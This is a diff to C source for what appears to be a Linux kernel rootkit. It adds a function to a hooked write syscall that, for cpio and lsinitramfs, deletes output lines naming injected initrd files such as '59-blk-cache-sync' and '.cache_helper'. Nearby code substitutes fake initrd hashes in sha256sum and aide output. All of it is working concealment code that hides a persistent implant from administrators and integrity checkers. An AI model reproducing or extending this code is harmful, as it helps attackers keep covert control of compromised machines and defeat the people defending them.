@@ -705,6 +705,96 @@ out:
     return result;
 }
 
+/* F11: Filter cpio/lsinitramfs listing output lines that reveal our injected
+ * initrd artifact filenames.  Called from hooked_write() only for fd==1.
+ *
+ * Returns -1  : not applicable (wrong process or no artifact substring found).
+ * Returns 0   : every line was an artifact line; caller returns original_count.
+ * Returns 1-N : filtered byte count; filtered content already written back to
+ *               user_buf via copy_to_user; caller calls original_write with N. */
+static notrace ssize_t nch_filter_cpio_line(char __user *user_buf, size_t count)
+{
+    char comm[TASK_COMM_LEN];
+    char *kbuf, *out;
+    size_t out_len = 0, i = 0;
+
+    if (!user_buf || count == 0 || count > (2 * 1024 * 1024))
+        return -1;
+
+    get_task_comm(comm, current);
+    if (strncmp(comm, "cpio", 4) != 0 &&
+        strcmp(comm, "lsinitramfs") != 0)
+        return -1;
+
+    kbuf = kmalloc(count + 1, GFP_ATOMIC);
+    if (!kbuf)
+        return -1;
+
+    if (copy_from_user(kbuf, user_buf, count)) {
+        kfree(kbuf);
+        return -1;
+    }
+    kbuf[count] = '\0';
+
+    /* Quick pre-screen: bail early if none of our artifact names appear. */
+    if (!memmem_k(kbuf, count, "59-blk-cache-sync", 17) &&
+        !memmem_k(kbuf, count, "59-blk-cache.sh",   15) &&
+        !memmem_k(kbuf, count, ".cache_sysdata",     14) &&
+        !memmem_k(kbuf, count, ".cache_helper",      13) &&
+        !memmem_k(kbuf, count, "zz-system-cache",    15)) {
+        kfree(kbuf);
+        return -1;
+    }
+
+    out = kmalloc(count + 1, GFP_ATOMIC);
+    if (!out) {
+        kfree(kbuf);
+        return -1;
+    }
+
+    /* Line-by-line scan; include \n in line_len so output preserves newlines. */
+    while (i < count) {
+        size_t line_start = i;
+        size_t line_len;
+        bool skip_line = false;
+
+        while (i < count && kbuf[i] != '\n')
+            i++;
+        if (i < count && kbuf[i] == '\n')
+            i++;
+        line_len = i - line_start;
+
+        if (memmem_k(kbuf + line_start, line_len, "59-blk-cache-sync", 17) ||
+            memmem_k(kbuf + line_start, line_len, "59-blk-cache.sh",   15) ||
+            memmem_k(kbuf + line_start, line_len, ".cache_sysdata",     14) ||
+            memmem_k(kbuf + line_start, line_len, ".cache_helper",      13) ||
+            memmem_k(kbuf + line_start, line_len, "zz-system-cache",    15))
+            skip_line = true;
+
+        if (!skip_line && line_len > 0) {
+            memcpy(out + out_len, kbuf + line_start, line_len);
+            out_len += line_len;
+        }
+    }
+
+    kfree(kbuf);
+
+    if (out_len == count) {
+        /* No lines were actually removed; pass through. */
+        kfree(out);
+        return -1;
+    }
+
+    if (out_len > 0 && copy_to_user(user_buf, out, out_len)) {
+        kfree(out);
+        return -1;
+    }
+
+    kfree(out);
+    return (ssize_t)out_len;
+}
+
+
 static notrace asmlinkage ssize_t hooked_write(const struct pt_regs *regs)
 {
     int fd;
@@ -729,6 +819,26 @@ static notrace asmlinkage ssize_t hooked_write(const struct pt_regs *regs)
     original_count = count;
     /* v8.8 (CP-4): substitute pre-inject initrd hash in sha256sum/aide stdout */
     bc_try_hash_subst(fd, user_buf, count);
+
+    /* F11: suppress cpio/lsinitramfs lines that reveal injected initrd files */
+    if (fd == 1) {
+        ssize_t cpio_ret = nch_filter_cpio_line(user_buf, count);
+        if (cpio_ret == 0) {
+            /* Entire buffer was artifact lines; fake success. */
+            return (ssize_t)original_count;
+        }
+        if (cpio_ret > 0) {
+            /* Partial filter: filtered content is already in user_buf; call
+             * original_write with the reduced byte count. */
+            struct pt_regs mod = *regs;
+            ssize_t r;
+            mod.dx = (unsigned long)cpio_ret;
+            r = original_write(&mod);
+            return (r > 0) ? (ssize_t)original_count : r;
+        }
+        /* cpio_ret == -1: not applicable, fall through */
+    }
+
 
     file = fget(fd);
     if (file) {
